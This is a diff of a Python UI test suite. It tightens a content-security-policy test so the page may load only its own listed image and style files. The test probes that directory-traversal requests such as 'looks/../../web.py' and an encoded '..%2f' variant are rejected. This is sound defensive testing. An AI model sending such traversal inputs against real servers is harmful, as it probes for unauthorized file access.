-        self.assertTrue({"Deny 1", "Allow 1", "Add a note 1", "Deny 2", "Allow 2", "next", "log", "text", "look"} <= set(stops), stops)
+        self.assertTrue({"Deny 1", "Allow 1", "Add a note 1", "Deny 2", "Allow 2", "next", "log", "text"} <= set(stops), stops)
 
     async def test_r8_the_page_is_as_high_as_its_window(self):
         """However long the conversation is, no wheel scrolls the sidebar and the message box away."""
@@ -3275,14 +3302,20 @@ class Redesign(UiCase):
             await expect(card.get_by_role("alert")).to_be_hidden()
             await self.start_over()
 
-    async def test_r9_the_content_policy_is_what_it_was(self):
+    async def test_r9_the_content_policy_lets_in_only_its_own_pictures(self):
         answer = await self.attacker.get(self.ui)
         self.assertEqual(answer.headers["content-security-policy"],
                          "default-src 'none'; script-src 'self'; style-src 'self'; connect-src 'self'; base-uri 'none'; form-action 'none'; "
-                         "frame-ancestors 'none'; require-trusted-types-for 'script'; trusted-types 'none'")
+                         f"frame-ancestors 'none'; require-trusted-types-for 'script'; trusted-types 'none'; img-src {self.ui}looks/")
         self.assertNotRegex(await answer.text(), r"(?i)\sstyle=|<style|<script(?! src=\"app\.js\")|https?://|\son\w+=")
         loaded = {url.removeprefix(self.ui).split("?")[0] for url in self.asked}
-        self.assertLessEqual(loaded, {"", "app.js", "app.css", "api/state", "api/changes"})
+        look = {"looks/default.css": "text/css", "looks/default.svg": "image/svg+xml", "looks/default-soft.webp": "image/webp", "looks/default.webp": "image/webp"}
+        self.assertLessEqual(loaded, {"", "app.js", "app.css", "api/state", "api/changes", *look})
+        for name, kind in look.items():
+            got = await self.attacker.get(self.ui + name)
+            self.assertEqual((got.status, got.headers["content-type"].split(";")[0], got.headers["content-security-policy"]), (200, kind, answer.headers["content-security-policy"]))
+        for name in ("looks", "looks/", "looks/..%2fapp.css", "looks/../../web.py", "looks/default", "looks/other.css"):  # only the files on the list
+            self.assertIn((await self.attacker.get(self.ui + name)).status, (401, 404), name)
 
 
 if __name__ == "__main__":
